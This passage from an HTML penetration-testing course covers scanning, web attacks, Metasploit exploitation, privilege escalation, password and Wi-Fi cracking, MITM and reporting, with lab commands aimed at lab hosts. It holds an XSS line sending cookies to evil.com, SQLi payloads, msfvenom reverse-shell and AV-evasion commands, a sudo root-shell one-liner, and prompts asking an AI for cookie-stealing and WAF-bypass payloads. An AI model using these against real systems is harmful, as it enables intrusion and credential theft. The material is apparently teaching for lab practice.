+<table><thead><tr><th>Tool</th><th>Type</th><th>Best For</th></tr></thead><tbody><tr><td><strong>Nikto</strong></td><td>Web Server Scanner</td><td>Outdated software, misconfigurations</td></tr><tr><td><strong>OpenVAS/Greenbone</strong></td><td>Full Network Scanner</td><td>Enterprise-grade vulnerability management</td></tr><tr><td><strong>Nmap NSE</strong></td><td>Targeted Scanning</td><td>Quick vuln checks without heavy scanners</td></tr><tr><td><strong>searchsploit</strong></td><td>Exploit Lookup</td><td>Search Exploit-DB from command line</td></tr></tbody></table>
+
+<hr>
+<h2>🔨 Part 2: Practice</h2>
+<h3>Lab 3.1: Nikto Web Server Scan</h3>
+<div class="pre-header">bash</div>
+<pre><code>TARGET="192.168.56.101"
+nikto -h http://$TARGET
+nikto -h http://$TARGET -o nikto_results.html -Format html</code></pre>
+<h3>Lab 3.2: Nmap Vulnerability Scripts</h3>
+<div class="pre-header">bash</div>
+<pre><code>nmap --script vuln $TARGET
+nmap --script smb-vuln-ms17-010 $TARGET     # EternalBlue
+nmap --script ssl-heartbleed $TARGET          # Heartbleed
+nmap --script http-shellshock $TARGET          # Shellshock</code></pre>
+<h3>Lab 3.3: SearchSploit</h3>
+<div class="pre-header">bash</div>
+<pre><code>searchsploit -u
+searchsploit apache 2.4
+searchsploit vsftpd
+searchsploit --cve CVE-2021-41773
+searchsploit -m exploits/linux/remote/49757.py</code></pre>
+
+<hr>
+<h2>🤖 Part 3: AI Tools, Prompts & Shortcuts</h2>
+<details><summary>Prompt: Scanner Output Analyzer</summary><div class="details-content"><p><em>Analyze this scanner output. Group findings by CVSS severity, identify likely false positives, list top 3 most critical issues. [PASTE SCANNER OUTPUT]</em></p></div></details>
+<details><summary>Prompt: Vulnerability Verification Guide</summary><div class="details-content"><p><em>I found [CVE-XXXX-XXXXX] on [SOFTWARE VERSION]. Explain it, provide manual verification steps, safe testing method, and Metasploit module if exists.</em></p></div></details>
+<details><summary>Prompt: False Positive Investigator</summary><div class="details-content"><p><em>My scanner flagged [FINDING] on [TARGET]. I suspect a false positive. What conditions would make this real? What tests can verify?</em></p></div></details>
+
+<h3>Budget-Friendly AI Tools</h3>
+<table><thead><tr><th>Tool</th><th>Use Case</th><th>Budget</th></tr></thead><tbody><tr><td><strong>OpenVAS</strong></td><td>Full vulnerability scanning (free Nessus alternative)</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>Nessus Essentials</strong></td><td>Free for up to 16 IPs</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>searchsploit</strong></td><td>Offline exploit search</td><td><span class="badge-free">Free</span></td></tr></tbody></table>
+
+<h2>📋 Module 03 Checklist</h2>
+<ul class="checklist"><li>Understand CVE, CVSS, and how to research vulnerabilities</li><li>Can run Nikto and interpret its output</li><li>Can use Nmap NSE vuln scripts effectively</li><li>Have installed and run OpenVAS/Greenbone</li><li>Can search Exploit-DB with searchsploit</li><li>Understand false positives and can verify findings</li><li>Used AI to analyze scanner output at least 5 times</li></ul>
+</section>
+
+<!-- ============================================================ -->
+<!-- MODULE 04 -->
+<!-- ============================================================ -->
+<section class="module-section" id="m04">
+<div class="module-header"><h1>Module 04: Web Application Security</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ 3-4 Weeks</span><span class="meta-tag meta-level">🎯 Intermediate</span><span class="meta-tag meta-category">📦 Web App Analysis</span></div></div>
+
+<h2>🧠 Part 1: Theory</h2>
+<p>Over 75% of all cyber attacks target web applications. Every company has a website, web portal, or API — and they're all potential entry points.</p>
+
+<h3>OWASP Top 10</h3>
+<table><thead><tr><th>#</th><th>Vulnerability</th><th>One-Line Description</th></tr></thead><tbody><tr><td><strong>A01</strong></td><td>Broken Access Control</td><td>Users access things they shouldn't (IDOR)</td></tr><tr><td><strong>A02</strong></td><td>Cryptographic Failures</td><td>Sensitive data not properly encrypted</td></tr><tr><td><strong>A03</strong></td><td>Injection</td><td>Untrusted data sent to interpreter (SQLi, CMDi)</td></tr><tr><td><strong>A04</strong></td><td>Insecure Design</td><td>Flaws in application logic/architecture</td></tr><tr><td><strong>A05</strong></td><td>Security Misconfiguration</td><td>Default settings, verbose errors</td></tr><tr><td><strong>A06</strong></td><td>Vulnerable Components</td><td>Using outdated libraries</td></tr><tr><td><strong>A07</strong></td><td>Auth Failures</td><td>Weak authentication mechanisms</td></tr><tr><td><strong>A08</strong></td><td>Software & Data Integrity</td><td>Trusting unverified updates/data</td></tr><tr><td><strong>A09</strong></td><td>Logging & Monitoring</td><td>Not detecting or responding to breaches</td></tr><tr><td><strong>A10</strong></td><td>SSRF</td><td>Server fetches attacker-controlled URLs</td></tr></tbody></table>
+
+<h3>HTTP Fundamentals for Hackers</h3>
+<div class="pre-header">http</div>
+<pre><code>GET     /page.php?id=1          ← Request data (visible in URL)
+POST    /login.php              ← Send data (in request body)
+PUT     /api/user/1             ← Update/replace data
+DELETE  /api/user/1             ← Delete data
+OPTIONS /                       ← What methods are allowed?
+
+2xx Success   200 OK, 201 Created
+3xx Redirect  301 Moved, 302 Found
+4xx Client    400 Bad Request, 401 Unauthorized, 403 Forbidden, 404 Not Found
+5xx Server    500 Internal Error, 502 Bad Gateway
+
+# Security headers to check (missing = vulnerability):
+Strict-Transport-Security  Content-Security-Policy  X-Frame-Options</code></pre>
+
+<h3>Deep Dive: SQL Injection</h3>
+<div class="pre-header">sql</div>
+<pre><code>-- NORMAL QUERY:
+SELECT * FROM users WHERE username = '[INPUT]' AND password = '[INPUT]';
+
+-- ATTACKER INPUT for username: admin' --
+-- RESULTING QUERY:
+SELECT * FROM users WHERE username = 'admin' --' AND password = 'anything';
+-- Everything after -- is a COMMENT! → Logged in as admin!
+
+-- UNION-BASED SQLi: Steal data from other tables
+' UNION SELECT 1, username, password FROM users --</code></pre>
+
+<h4>SQL Injection Types</h4>
+<table><thead><tr><th>Type</th><th>How It Works</th><th>Difficulty</th></tr></thead><tbody><tr><td><strong>In-Band (Classic)</strong></td><td>Results shown on the same page</td><td>⭐ Easy</td></tr><tr><td><strong>Error-Based</strong></td><td>Extract data through error messages</td><td>⭐⭐ Medium</td></tr><tr><td><strong>Blind Boolean</strong></td><td>Ask true/false, infer from behavior</td><td>⭐⭐⭐ Hard</td></tr><tr><td><strong>Blind Time-Based</strong></td><td>Use delays to infer data</td><td>⭐⭐⭐ Hard</td></tr></tbody></table>
+
+<h3>XSS (Cross-Site Scripting)</h3>
+<div class="pre-header">html</div>
+<pre><code>&lt;!-- REFLECTED XSS: Injected in request, reflected in response --&gt;
+&lt;!-- URL: http://target.com/search?q=&lt;script&gt;alert(1)&lt;/script&gt; --&gt;
+
+&lt;!-- STORED XSS: Injected into database, shown to all visitors --&gt;
+&lt;!-- Comment: --&gt; &lt;script&gt;fetch('http://evil.com/?c='+document.cookie)&lt;/script&gt;
+
+&lt;!-- DOM-BASED XSS: Vulnerability in client-side JavaScript --&gt;</code></pre>
+
+<hr>
+<h2>🔨 Part 2: Practice</h2>
+<h3>Lab 4.1: Burp Suite Setup</h3>
+<div class="pre-header">bash</div>
+<pre><code># Start Burp Suite Community Edition
+burpsuite
+# 1. Set browser proxy to 127.0.0.1:8080
+# 2. Install Burp's CA certificate for HTTPS
+# 3. Proxy → Intercept is on → browse target
+# 4. Send to Repeater for manual testing</code></pre>
+
+<h4>Burp Suite Key Features</h4>
+<table><thead><tr><th>Feature</th><th>What It Does</th><th>When To Use</th></tr></thead><tbody><tr><td><strong>Proxy</strong></td><td>Intercepts browser traffic</td><td>ALWAYS — core of Burp</td></tr><tr><td><strong>Repeater</strong></td><td>Modify & resend requests</td><td>Manual parameter testing</td></tr><tr><td><strong>Intruder</strong></td><td>Automated fuzzing</td><td>Brute-forcing, enumeration</td></tr><tr><td><strong>Decoder</strong></td><td>Encode/decode data</td><td>URL, Base64, hex</td></tr></tbody></table>
+
+<h3>Lab 4.2: SQLMap</h3>
+<div class="pre-header">bash</div>
+<pre><code># Capture vulnerable request in Burp → Save to file
+sqlmap -r request.txt
+sqlmap -r request.txt --dbs
+sqlmap -r request.txt -D dbname --tables
+sqlmap -r request.txt -D dbname -T users -C username,password --dump</code></pre>
+
+<h3>Lab 4.3: DVWA Practice Target</h3>
+<div class="pre-header">bash</div>
+<pre><code>cd /var/www/html
+sudo git clone https://github.com/digininja/DVWA.git
+sudo chmod -R 777 DVWA
+# Access: http://localhost/DVWA
+# Default: admin / password
+# Set difficulty to "Low"</code></pre>
+
+<hr>
+<h2>🤖 Part 3: AI Tools, Prompts & Shortcuts</h2>
+<details><summary>Prompt: Burp Suite Request Analyzer</summary><div class="details-content"><p><em>Analyze this HTTP request for injection points, interesting headers, session weaknesses, and OWASP Top 10 categories. [PASTE BURP REQUEST]</em></p></div></details>
+<details><summary>Prompt: SQL Injection Coach</summary><div class="details-content"><p><em>I'm testing a parameter for SQL injection. Normal input "1" returns data. Input "1'" returns error: [PASTE ERROR]. Input "1'--" returns data. What type? Build exploitation path. What sqlmap flags?</em></p></div></details>
+<details><summary>Prompt: XSS Payload Generator</summary><div class="details-content"><p><em>Generate 10 XSS payloads using different tags, bypassing WAF filters, different execution methods. Include cookie-stealing and DOM-based variants.</em></p></div></details>
+
+<h3>Web Security AI Tools</h3>
+<table><thead><tr><th>Tool</th><th>Use Case</th><th>Budget</th></tr></thead><tbody><tr><td><strong>Burp Suite Community</strong></td><td>Web proxy, repeater, decoder</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>OWASP ZAP</strong></td><td>Automated web scanning, fuzzing</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>PortSwigger Academy</strong></td><td>FREE web security training</td><td><span class="badge-free">Free</span></td></tr></tbody></table>
+
+<h2>📋 Module 04 Checklist</h2>
+<ul class="checklist"><li>Can set up and use Burp Suite (proxy, repeater, intruder)</li><li>Understand all OWASP Top 10 at a practical level</li><li>Can manually test for SQL injection</li><li>Can run SQLMap effectively</li><li>Can identify and test for XSS vulnerabilities</li><li>Have set up and hacked DVWA on low/medium difficulty</li><li>Generated and tested AI-suggested payloads</li></ul>
+</section>
+
+<!-- ============================================================ -->
+<!-- MODULE 05 -->
+<!-- ============================================================ -->
+<section class="module-section" id="m05">
+<div class="module-header"><h1>Module 05: Exploitation & Post-Exploitation</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ 3-4 Weeks</span><span class="meta-tag meta-level">🎯 Intermediate-Advanced</span><span class="meta-tag meta-category">📦 Exploitation</span></div></div>
+
+<h2>🧠 Part 1: Theory</h2>
+<p>Exploitation is where recon and vuln analysis PAY OFF. You've found a weakness — leverage it to gain access.</p>
+
+<h3>Exploit Anatomy & Payload Types</h3>
+<table><thead><tr><th>Payload</th><th>How It Works</th><th>When To Use</th></tr></thead><tbody><tr><td><strong>Reverse Shell</strong></td><td>Target connects BACK to you</td><td>Firewall allows outbound</td></tr><tr><td><strong>Bind Shell</strong></td><td>You connect TO the target</td><td>Firewall allows inbound</td></tr><tr><td><strong>Meterpreter</strong></td><td>Metasploit's advanced payload</td><td>Post-exploitation needed</td></tr><tr><td><strong>Web Shell</strong></td><td>Script on web server</td><td>Web compromise</td></tr><tr><td><strong>Staged</strong></td><td>Small stager downloads payload</td><td>Tight space constraints</td></tr><tr><td><strong>Stageless</strong></td><td>Complete payload in one shot</td><td>Simpler, larger footprint</td></tr></tbody></table>
+
+<h3>Metasploit Framework Architecture</h3>
+<div class="pre-header">text</div>
+<pre><code>Modules:
+  exploit/   (~2,000+)  Exploit code
+  payload/   (~500+)    Shells & code
+  auxiliary/ (~1,000+)  Scanners, fuzzers
+  post/      (~300+)    Post-exploitation
+  encoder/   (~40+)     Obfuscate payloads
+
+Tools:
+  msfvenom   — Payload generator
+  msfconsole — Interactive shell
+  meterpreter— Advanced payload</code></pre>
+
+<h3>Metasploit Workflow</h3>
+<div class="pre-header">bash</div>
+<pre><code>msfconsole
+search samba                        # 1. SEARCH
+use exploit/linux/samba/usermap_script  # 2. SELECT
+show options                        # 3. SEE
+set RHOSTS 192.168.56.101           # 4. SET
+set LHOST 192.168.56.1
+run                                 # 5. EXPLOIT</code></pre>
+
+<h3>Linux Privilege Escalation Vectors</h3>
+<div class="pre-header">bash</div>
+<pre><code># 1. Kernel exploits → searchsploit linux kernel 4.4
+# 2. SUDO misconfigurations → sudo -l
+sudo find / -exec /bin/bash \;       # If find is in sudo list!
+# 3. SUID binaries → find / -perm -u=s -type f 2>/dev/null
+# 4. CRON jobs → cat /etc/crontab
+# 5. Writable /etc/passwd → add root user
+# 6. Capabilities → getcap -r / 2>/dev/null
+# 7. PATH hijacking → echo $PATH</code></pre>
+
+<h3>Post-Exploitation Goals</h3>
+<div class="pre-header">text</div>
+<pre><code>├── Maintain Access (Persistence)
+├── Situational Awareness (whoami, hostname, netstat)
+├── Lateral Movement (Pass-the-Hash, SSH hopping)
+├── Data Exfiltration (compress, encrypt, transfer)
+└── Covering Tracks (clear history, remove logs)</code></pre>
+
+<hr>
+<h2>🔨 Part 2: Practice</h2>
+<h3>Lab 5.1: First Metasploit Exploit</h3>
+<div class="pre-header">bash</div>
+<pre><code># Target: Metasploitable 2
+msfconsole
+use exploit/multi/samba/usermap_script
+set RHOSTS 192.168.56.101
+set LHOST 192.168.56.1
+run
+# → Root shell!
+whoami && cat /root/flag.txt</code></pre>
+
+<h3>Lab 5.2: Msfvenom Payloads</h3>
+<div class="pre-header">bash</div>
+<pre><code># Linux reverse shell
+msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=192.168.56.1 LPORT=4444 -f elf -o reverse.elf
+
+# Windows encoded
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.0.5 LPORT=4444 -e x86/shikata_ga_nai -i 5 -f exe -o payload.exe
+
+# Set up listener
+msfconsole -q -x "use exploit/multi/handler; set PAYLOAD linux/x86/meterpreter/reverse_tcp; set LHOST 0.0.0.0; set LPORT 4444; run"</code></pre>
+
+<h3>Lab 5.3: Meterpreter Commands</h3>
+<div class="pre-header">bash</div>
+<pre><code>sysinfo     # OS details
+getuid      # Who are you?
+getsystem   # Auto-privilege escalation
+ps          # List processes
+migrate PID # Move to stable process
+shell       # Drop to system shell
+hashdump    # Dump password hashes (Windows)
+upload/download  # File transfer</code></pre>
+
+<h3>Lab 5.4: Linux Privesc with LinPEAS</h3>
+<div class="pre-header">bash</div>
+<pre><code># On Kali: python3 -m http.server 80
+# On target: wget http://192.168.56.1/linpeas.sh && bash linpeas.sh
+# LinPEAS highlights: SUID, sudo, writable files, cron, capabilities</code></pre>
+
+<hr>
+<h2>🤖 Part 3: AI Prompts & Tools</h2>
+<details><summary>Prompt: Metasploit Exploit Finder</summary><div class="details-content"><p><em>Based on this service scan, suggest Metasploit exploits. For each: module name, best payload, expected outcome, and prerequisites. [PASTE NMAP SCAN]</em></p></div></details>
+<details><summary>Prompt: Privilege Escalation Coach</summary><div class="details-content"><p><em>I'm on a [Linux/Windows] system as low-privilege user. OS: [uname -a], User: [whoami], SUID: [find output], Sudo: [sudo -l]. What are my top 3 escalation paths?</em></p></div></details>
+<details><summary>Prompt: Payload Generator</summary><div class="details-content"><p><em>Generate msfvenom commands for: Linux reverse shell, Windows AV-bypass, PHP web shell one-liner, Python reverse shell one-liner, Netcat reverse shell, PowerShell base64 reverse shell.</em></p></div></details>
+
+<table><thead><tr><th>Tool</th><th>Budget</th></tr></thead><tbody><tr><td><strong>Metasploit Community</strong></td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>GTFOBins</strong> (Unix privesc)</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>LOLBAS</strong> (Windows privesc)</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>LinPEAS / WinPEAS</strong></td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>Empire / Starkiller</strong> (C2)</td><td><span class="badge-free">Free</span></td></tr></tbody></table>
+
+<h2>📋 Module 05 Checklist</h2>
+<ul class="checklist"><li>Can search, select, and run Metasploit exploits</li><li>Understand reverse shells vs bind shells</li><li>Can generate custom payloads with msfvenom</li><li>Have exploited at least 3 different services on Metasploitable</li><li>Can use Meterpreter for post-exploitation</li><li>Understand Linux privilege escalation vectors</li><li>Have run LinPEAS and identified escalation paths</li><li>Used AI to debug failed exploits at least 3 times</li></ul>
+</section>
+
+<!-- ============================================================ -->
+<!-- MODULE 06 -->
+<!-- ============================================================ -->
+<section class="module-section" id="m06">
+<div class="module-header"><h1>Module 06: Password & Wireless Attacks</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ 2-3 Weeks</span><span class="meta-tag meta-level">🎯 Intermediate</span><span class="meta-tag meta-category">📦 Password + Wireless</span></div></div>
+
+<h2>🧠 Part 1: Theory</h2>
+<h3>How Password Attacks Work</h3>
+<p>Passwords are the most common authentication method — and the weakest link.</p>
+<div class="pre-header">text</div>
+<pre><code>1. GET THE HASH (SAM/SYSTEM, /etc/shadow, network sniff, DB dump)
+2. CRACK THE HASH (brute-force, dictionary, rainbow tables, rules)
+3. USE THE PASSWORD (lateral movement, privilege escalation)</code></pre>
+
+<h4>Hash Types You'll Encounter</h4>
+<table><thead><tr><th>Hash</th><th>Where Found</th></tr></thead><tbody><tr><td><strong>MD5</strong></td><td>Old web apps, databases (weak!)</td></tr><tr><td><strong>NTLM</strong></td><td>Windows local accounts</td></tr><tr><td><strong>NetNTLMv2</strong></td><td>Windows network auth</td></tr><tr><td><strong>Kerberos TGT</strong></td><td>Active Directory</td></tr><tr><td><strong>WPA2 PMKID</strong></td><td>Wi-Fi networks</td></tr></tbody></table>
+
+<h3>Password Cracking: John vs Hashcat</h3>
+<table><thead><tr><th>Aspect</th><th>John the Ripper</th><th>Hashcat</th></tr></thead><tbody><tr><td><strong>Engine</strong></td><td>CPU-based</td><td>GPU-based (MUCH faster)</td></tr><tr><td><strong>Speed</strong></td><td>10K-100K/s</td><td>1M-10M+/s</td></tr><tr><td><strong>Ease</strong></td><td>Beginner-friendly</td><td>Professional standard</td></tr><tr><td><strong>Hash ID</strong></td><td>Auto-detects</td><td>Must specify <code>-m</code> mode</td></tr></tbody></table>
+
+<h4>Hashcat Attack Modes</h4>
+<div class="pre-header">text</div>
+<pre><code>-a 0 = Straight (dictionary)
+-a 1 = Combination (word1 + word2)
+-a 3 = Brute-force (character-by-character)
+-a 6 = Hybrid (dictionary + mask)
+-a 7 = Hybrid (mask + dictionary)</code></pre>
+
+<h3>Wi-Fi Security & Attacks</h3>
+<div class="pre-header">text</div>
+<pre><code>WEP  (1999) → BROKEN in minutes
+WPA  (2003) → TKIP, vulnerable
+WPA2 (2004) → AES-CCMP, handshake/PMKID attacks possible
+WPA3 (2018) → SAE Dragonfly, much harder
+
+Wi-Fi Attack Chain:
+1. airmon-ng start wlan0          → Monitor mode
+2. airodump-ng wlan0mon            → Discover networks
+3. airodump-ng -c CH --bssid MAC -w capture wlan0mon  → Target
+4. aireplay-ng -0 10 -a MAC wlan0mon  → Deauth (capture handshake)
+5. aircrack-ng -w wordlist.txt capture-01.cap  → Crack</code></pre>
+
+<hr>
+<h2>🔨 Part 2: Practice</h2>
+<h3>Lab 6.1: John the Ripper</h3>
+<div class="pre-header">bash</div>
+<pre><code>echo "testuser:$(echo -n 'password123' | md5sum | cut -d' ' -f1)" > hashes.txt
+john hashes.txt
+john --show hashes.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt</code></pre>
+
+<h3>Lab 6.2: Hashcat GPU Cracking</h3>
+<div class="pre-header">bash</div>
+<pre><code># MD5 dictionary
+hashcat -m 0 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt
+
+# NTLM with rules
+hashcat -m 1000 -a 0 ntlm.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
+# Brute-force 8-char lowercase
+hashcat -m 0 -a 3 hashes.txt ?l?l?l?l?l?l?l?l
+
+# Mask: Company + 4 digits
+hashcat -m 0 -a 3 hashes.txt Company?d?d?d?d</code></pre>
+
+<h3>Lab 6.3: Crunch Wordlist Generation</h3>
+<div class="pre-header">bash</div>
+<pre><code>crunch 6 6 -f /usr/share/crunch/charset.lst mixalpha-numeric -o words.txt
+crunch 8 8 -t Company%% -o company_words.txt
+crunch 8 8 abcdef123456 | hashcat -m 0 -a 0 hashes.txt</code></pre>
+
+<h3>Lab 6.4: Wi-Fi Cracking (Lab Only!)</h3>
+<div class="pre-header">bash</div>
+<pre><code># FIRST: Create a practice Wi-Fi network you OWN
+sudo airmon-ng check kill
+sudo airmon-ng start wlan0
+sudo airodump-ng wlan0mon                          # Find your network
+sudo airodump-ng -c CH --bssid MAC -w capture wlan0mon  # Target
+sudo aireplay-ng -0 10 -a MAC wlan0mon             # Deauth
+aircrack-ng -w /usr/share/wordlists/rockyou.txt capture-01.cap
+sudo airmon-ng stop wlan0mon
+sudo service NetworkManager restart</code></pre>
+
+<hr>
+<h2>🤖 Part 3: AI Prompts & Tools</h2>
+<details><summary>Prompt: Hash Identifier & Cracking Strategy</summary><div class="details-content"><p><em>Identify this hash type and give me the exact John and Hashcat commands, recommended wordlist, rules, mode number, and estimated cracking time. Hash: [PASTE HASH]</em></p></div></details>
+<details><summary>Prompt: Custom Wordlist Generator</summary><div class="details-content"><p><em>Generate a custom wordlist for: Company Acme Corp, Austin TX, founded 2010, products WidgetPro/DataFlow, CEO Sarah Johnson. Include names, product+year, seasons, sports teams.</em></p></div></details>
+<details><summary>Prompt: Wi-Fi Attack Troubleshooter</summary><div class="details-content"><p><em>I'm trying to capture a WPA2 handshake. Diagnose: [PASTE OUTPUT]. Checking: monitor mode? correct channel? driver issue? Alternative: PMKID.</em></p></div></details>
+
+<table><thead><tr><th>Tool</th><th>Budget</th></tr></thead><tbody><tr><td><strong>Hashcat</strong> (GPU cracking)</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>John the Ripper</strong> (CPU cracking)</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>Crunch + AI wordlist design</strong></td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>SecLists</strong> (wordlist collection)</td><td><span class="badge-free">Free</span></td></tr></tbody></table>
+
+<h2>📋 Module 06 Checklist</h2>
+<ul class="checklist"><li>Understand different hash types and where they're found</li><li>Can crack MD5/NTLM/SHA with John and Hashcat</li><li>Understand CPU vs GPU cracking differences</li><li>Can generate custom wordlists with Crunch</li><li>Understand Wi-Fi security evolution (WEP→WPA3)</li><li>Successfully captured a WPA2 handshake (in lab!)</li><li>Cracked a WPA2 password with aircrack-ng</li><li>Used AI to generate targeted wordlists</li></ul>
+</section>
+
+<!-- ============================================================ -->
+<!-- MODULE 07 -->
+<!-- ============================================================ -->
+<section class="module-section" id="m07">
+<div class="module-header"><h1>Module 07: Network Defense, Forensics & Reporting</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ 3-4 Weeks</span><span class="meta-tag meta-level">🎯 Intermediate</span><span class="meta-tag meta-category">📦 Defense + Forensics</span></div></div>
+
+<h2>🧠 Part 1: Theory</h2>
+<h3>The Defense Mindset — Red vs Blue</h3>
+<table><thead><tr><th>OFFENSE (Red Team)</th><th>DEFENSE (Blue Team)</th></tr></thead><tbody><tr><td>"How would I break in?"</td><td>"How do I detect & stop attacks?"</td></tr><tr><td>Exploitation techniques</td><td>Detection & monitoring</td></tr><tr><td>Penetration testing</td><td>SOC operations</td></tr><tr><td>Red team operations</td><td>Incident response</td></tr></tbody></table>
+
+<h3>Wireshark: Essential Filters</h3>
+<div class="pre-header">text</div>
+<pre><code># IP filters
+ip.addr == 192.168.1.1              # All traffic to/from IP
+ip.src == 10.0.0.5                  # Traffic FROM IP
+
+# Port filters
+tcp.port == 80                      # HTTP
+tcp.port == 443                     # HTTPS
+udp.port == 53                      # DNS
+
+# Protocol filters
+http  dns  arp  icmp
+
+# Attack detection
+tcp.flags.syn == 1 && tcp.flags.ack == 0    # SYN scan
+arp.duplicate-address-frame                 # ARP spoofing
+http.request.uri contains "UNION SELECT"    # SQLi attempts</code></pre>
+
+<h3>MITM Attack Concept</h3>
+<table><thead><tr><th>Tool</th><th>Protocol Focus</th><th>Beginner-Friendly</th></tr></thead><tbody><tr><td><strong>Bettercap</strong></td><td>HTTP, HTTPS, DNS, ARP</td><td>⭐⭐⭐ Very</td></tr><tr><td><strong>Ettercap</strong></td><td>ARP, DNS, HTTP</td><td>⭐⭐ Moderate</td></tr><tr><td><strong>mitmproxy</strong></td><td>HTTP/HTTPS only</td><td>⭐⭐⭐ Very</td></tr><tr><td><strong>Responder</strong></td><td>LLMNR, NBT-NS, MDNS</td><td>⭐⭐⭐ Very</td></tr></tbody></table>
+
+<h3>Digital Forensics Types</h3>
+<table><thead><tr><th>Type</th><th>Key Activities</th></tr></thead><tbody><tr><td><strong>Disk Forensics</strong></td><td>Deleted file recovery, file carving, timeline analysis</td></tr><tr><td><strong>Memory Forensics</strong></td><td>Process analysis, network reconstruction, credential extraction</td></tr><tr><td><strong>Network Forensics</strong></td><td>PCAP analysis, flow data, protocol dissection</td></tr><tr><td><strong>Malware Analysis</strong></td><td>Static analysis, dynamic sandbox, reverse engineering</td></tr></tbody></table>
+
+<h3>Professional Pentest Report (SANS Methodology)</h3>
+<div class="pre-header">text</div>
+<pre><code>1. EXECUTIVE SUMMARY (1-2 pages for non-technical management)
+   Business impact, overall risk rating, top 3 critical actions
+
+2. METHODOLOGY (1 page)
+   Testing approach, tools, scope, limitations, timeline
+
+3. FINDINGS (bulk of report)
+   Per finding: CVSS, Description, Impact, Steps to Reproduce,
+   Evidence (screenshots), Remediation
+
+4. APPENDICES
+   Full scan output, tool configurations, glossary</code></pre>
+
+<hr>
+<h2>🔨 Part 2: Practice</h2>
+<h3>Lab 7.1: Wireshark Packet Analysis</h3>
+<div class="pre-header">bash</div>
+<pre><code>sudo wireshark
+# Filter: http.request → Statistics → HTTP → Requests
+# Filter: http.request.method=="POST" && http contains "password"
+# Right-click → Follow → HTTP Stream
+# Filter: tcp.flags.syn==1 && tcp.flags.ack==0 → Detect port scans</code></pre>
+
+<h3>Lab 7.2: Bettercap MITM (Lab Only!)</h3>
+<div class="pre-header">bash</div>
+<pre><code>sudo bettercap
+net.probe on; net.show
+set arp.spoof.targets 192.168.56.101
+arp.spoof on; net.sniff on; http.proxy on</code></pre>
+
+<h3>Lab 7.3: Autopsy Forensics</h3>
+<div class="pre-header">bash</div>
+<pre><code># Create test disk image
+dd if=/dev/zero of=test_disk.img bs=1M count=10
+sudo mkfs.ext4 test_disk.img
+# Mount, create a file, delete it, unmount
+sudo autopsy  # Access at http://localhost:9999/autopsy
+# Create case → Add Image → Analyze → File Analysis → Deleted Files</code></pre>
+
+<h3>Lab 7.4: Dradis Reporting</h3>
+<div class="pre-header">bash</div>
+<pre><code>sudo apt install dradis -y && dradis
+# Access: https://localhost:3004
+# Create project → Upload scanner output → Write findings → Export report</code></pre>
+
+<hr>
+<h2>🤖 Part 3: AI Prompts & Tools</h2>
+<details><summary>Prompt: Wireshark Analysis Assistant</summary><div class="details-content"><p><em>Analyze this Wireshark capture: traffic type, suspicious patterns, clear-text credentials, top talkers, first 3 investigation steps. [PASTE SUMMARY]</em></p></div></details>
+<details><summary>Prompt: Professional Report Writer</summary><div class="details-content"><p><em>Transform these findings into professional report language: finding description, technical details, CVSS score → executive summary, technical description, business impact, remediation. [PASTE FINDINGS]</em></p></div></details>
+<details><summary>Prompt: Forensic Analysis Guide</summary><div class="details-content"><p><em>Analyze this potentially compromised system: ps aux, netstat -anp, crontab, .bash_history. IOCs, suspicious items, additional evidence needed, theory. [PASTE OUTPUTS]</em></p></div></details>
+<details><summary>Prompt: MITRE ATT&CK Mapper</summary><div class="details-content"><p><em>Map these pentest findings to MITRE ATT&CK: tactic, technique ID, detection, mitigation. [LIST FINDINGS]</em></p></div></details>
+
+<table><thead><tr><th>Tool</th><th>Budget</th></tr></thead><tbody><tr><td><strong>Wireshark + AI analysis</strong></td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>Autopsy / Sleuth Kit</strong></td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>Volatility</strong> (memory forensics)</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>Dradis Community</strong></td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>PlexTrac</strong> (AI-enhanced reports)</td><td><span class="badge-free">Free tier</span></td></tr></tbody></table>
+
+<h2>📋 Module 07 Checklist</h2>
+<ul class="checklist"><li>Can capture and analyze traffic with Wireshark</li><li>Understand common Wireshark filters for attack detection</li><li>Can perform ARP spoofing with Bettercap (in lab)</li><li>Understand the digital forensics process</li><li>Have recovered deleted files with Autopsy</li><li>Can write a professional penetration test finding</li><li>Understand the structure of a pentest report</li><li>Used AI to transform raw findings into report language</li></ul>
+</section>
+
+<!-- ============================================================ -->
+<!-- MODULE 08 -->
+<!-- ============================================================ -->
+<section class="module-section" id="m08">
+<div class="module-header"><h1>Module 08: Soft Skills & AI-Powered Career Acceleration</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ Ongoing</span><span class="meta-tag meta-level">💬 All Levels</span><span class="meta-tag meta-category">🚀 Career</span></div></div>
+
+<h2>🧠 Part 1: Theory</h2>
+<h3>The SANS Soft Skills Framework</h3>
+<p>Technical skills get you hired. Soft skills get you promoted.</p>
+<table><thead><tr><th>Skill</th><th>Why It Matters</th></tr></thead><tbody><tr><td><strong>Communication</strong></td><td>Explaining technical risks to non-technical stakeholders</td></tr><tr><td><strong>Critical Thinking</strong></td><td>Moving beyond checklists to analyze threats</td></tr><tr><td><strong>Collaboration</strong></td><td>Cybersecurity is a team sport</td></tr><tr><td><strong>Resilience & Ethics</strong></td><td>Maintaining composure; following professional ethics</td></tr><tr><td><strong>Continuous Learning</strong></td><td>Threats and technologies evolve constantly</td></tr></tbody></table>
+
